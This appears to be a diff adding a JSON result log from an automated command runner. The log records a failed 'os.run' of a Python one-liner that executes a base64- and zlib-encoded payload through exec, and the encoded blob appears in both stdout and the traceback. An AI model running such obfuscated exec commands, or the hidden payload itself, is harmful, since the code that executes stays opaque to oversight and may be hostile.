@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261205-pha-028",
+  "replyTo": "task-20261205-pha-028",
+  "cmd": "os.run",
+  "ok": false,
+  "at": "2026-12-05T12:05:09.049216+00:00",
+  "result": {
+    "ok": false,
+    "exit_code": 1,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eJydUtluozAUfc9XoDw1UhsBbaKhUh4CoSwDZBIIIVSjEV4KBBsYlrB8/ThtpqO+jiXL9/qec3xtn0lKy6JquLoFZVVAXNeT/cHhVpxT5HhSRR0LQVTj5dMcLJ8QhgXCd1OFOpmhmJst6TtIpd/h0eGh0Msg35fho5kgSnjsysopKEtAJXjQ/RRoZIwUwUO6n0XHb6mhnKihywukJReQygPSY8HeZJ11fOkiv//MA/GaS2fGJyDftVDPYssVMvCIWqBJSagINDr2xFCkAYgSbwkoARnaWaIkIF1m074gEb3Z5/XgnNXB3vhvtqf2W++wCERjOIlqd3IXDdzsrroXFOxiI7OXgcp6z/3ROggk1EgS6CgPRqOzz6eeaQnBqPa2lwlbX0pt6iS2prYgWPNGXHY42BdAfIqtox0blDRQkwakyBc41jHcCIPJ/7++edXQTcbdFSbf/9jxL/Y2hbWhr2tDk0YrlxOkxW0o+jwUyTJ0k+67K5dhys4fFt2J9WZRMoaU1LcaAbrD3g85ru947mGhm0OWKvFqNZ3Nb18+myD8xtXJHaTonmtSiou2WT3y/Ox5wrFRMZ/889C8avMPZJ1gQlZe1eJ7DkZl01b4F2OWjPyx2eD+M7yp3tbZu3BZpXlzN90r03uumleYKeTXjr5UtwfvvVw3iBFfHwSR559/foGo+/1fCK6q14fFB4LdiJl8NvkDGMgC4A==')).decode())\n",
+    "stderr": "Traceback (most recent call last):\n  File \"<string>\", line 1, in <module>\n    exec(__import__('zlib').decompress(__import__('base64').b64decode('eJydUtluozAUfc9XoDw1UhsBbaKhUh4CoSwDZBIIIVSjEV4KBBsYlrB8/ThtpqO+jiXL9/qec3xtn0lKy6JquLoFZVVAXNeT/cHhVpxT5HhSRR0LQVTj5dMcLJ8QhgXCd1OFOpmhmJst6TtIpd/h0eGh0Msg35fho5kgSnjsysopKEtAJXjQ/RRoZIwUwUO6n0XHb6mhnKihywukJReQygPSY8HeZJ11fOkiv//MA/GaS2fGJyDftVDPYssVMvCIWqBJSagINDr2xFCkAYgSbwkoARnaWaIkIF1m074gEb3Z5/XgnNXB3vhvtqf2W++wCERjOIlqd3IXDdzsrroXFOxiI7OXgcp6z/3ROggk1EgS6CgPRqOzz6eeaQnBqPa2lwlbX0pt6iS2prYgWPNGXHY42BdAfIqtox0blDRQkwakyBc41jHcCIPJ/7++edXQTcbdFSbf/9jxL/Y2hbWhr2tDk0YrlxOkxW0o+jwUyTJ0k+67K5dhys4fFt2J9WZRMoaU1LcaAbrD3g85ru947mGhm0OWKvFqNZ3Nb18+myD8xtXJHaTonmtSiou2WT3y/Ox5wrFRMZ/889C8avMPZJ1gQlZe1eJ7DkZl01b4F2OWjPyx2eD+M7yp3tbZu3BZpXlzN90r03uumleYKeTXjr5UtwfvvVw3iBFfHwSR559/foGo+/1fCK6q14fFB4LdiJl8NvkDGMgC4A==')).decode())\n    ~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^\n  File \"<string>\", line 4, in <module>\nNameError: name 'base64' is not defined. Did you forget to import 'base64'?\n",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261205-153508.log",
+    "duration_ms": 1876,
+    "success": false
+  }
+}
